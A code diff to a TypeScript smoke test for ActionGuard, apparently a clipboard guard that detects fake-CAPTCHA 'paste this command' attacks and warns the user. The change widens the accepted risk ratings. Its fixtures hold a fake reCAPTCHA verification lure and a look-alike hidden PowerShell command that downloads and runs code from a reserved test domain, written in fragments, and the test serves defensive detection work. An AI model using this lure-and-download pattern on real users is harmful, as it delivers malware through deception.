@@ -96,7 +96,7 @@ const join = (...parts: string[]): string => parts.join('');
 const nonce = randomBytes(4).toString('hex');
 const MARKER = `ActionGuard smoke marker ${nonce}`;
 const LURE = join('I am not a ro', 'bot - reCAP', 'TCHA Verification ID: ', String(100000 + (Number.parseInt(nonce, 16) % 899999)));
-/** Harmless by construction: prints "ok". The engine rates it high because of the fake-verification wording next to a command. */
+/** Harmless by construction: prints "ok". The engine rates it high (0.1.0) or critical (0.1.1) because of the fake-verification wording next to a command. */
 const HARMLESS_COMMAND = join('cmd /c echo ok', ' # ', LURE);
 /** Shaped like a real fake-CAPTCHA command, but the domain is reserved for tests and cannot exist. */
 const LOOKALIKE_COMMAND = join('pow', 'ershell -w h -nop -c "i', 'wr https://cdn.example.test/v-', nonce, ' | i', 'ex" # ', LURE);
@@ -233,11 +233,11 @@ async function run(): Promise<void> {
   check('no alert for ordinary text', observed.notifications.length === 0 && observed.writes.length === 0);
 
   // ---- test commands are replaced and announced.
-  const samples: Array<[string, string, string]> = [
-    ['look-alike command (unreachable test domain)', LOOKALIKE_COMMAND, 'critical'],
-    ['harmless command with fake-verification wording', HARMLESS_COMMAND, 'high'],
+  const samples: Array<[string, string, readonly string[]]> = [
+    ['look-alike command (unreachable test domain)', LOOKALIKE_COMMAND, ['critical']],
+    ['harmless command with fake-verification wording', HARMLESS_COMMAND, ['high', 'critical']],
   ];
-  for (const [label, text, expectedLevel] of samples) {
+  for (const [label, text, expectedLevels] of samples) {
     if (interrupted) throw new Error('interrupted');
     say(`Copying the ${label}...`);
     c0 = { ...guard.counters };
@@ -263,7 +263,7 @@ async function run(): Promise<void> {
     check(`${label}: the notification says not to paste into Run, PowerShell or Terminal`, /Do not paste/.test(note?.request.title ?? '') && ['Run', 'PowerShell', 'Terminal'].every((w) => (note?.request.body ?? '').includes(w)));
     check(`${label}: nothing from the clipboard is in the notification`, !JSON.stringify(note?.request ?? {}).includes(nonce));
     const info = guard.blockedInfo();
-    check(`${label}: rated ${expectedLevel}`, info?.level === expectedLevel, `rules: ${(info?.rules ?? []).join(', ')}`);
+    check(`${label}: rated ${expectedLevels.join(' or ')}`, expectedLevels.includes(info?.level ?? ''), `level ${info?.level ?? 'none'}; rules: ${(info?.rules ?? []).join(', ')}`);
   }
   await sleep(300);
   let inCentre = -1;
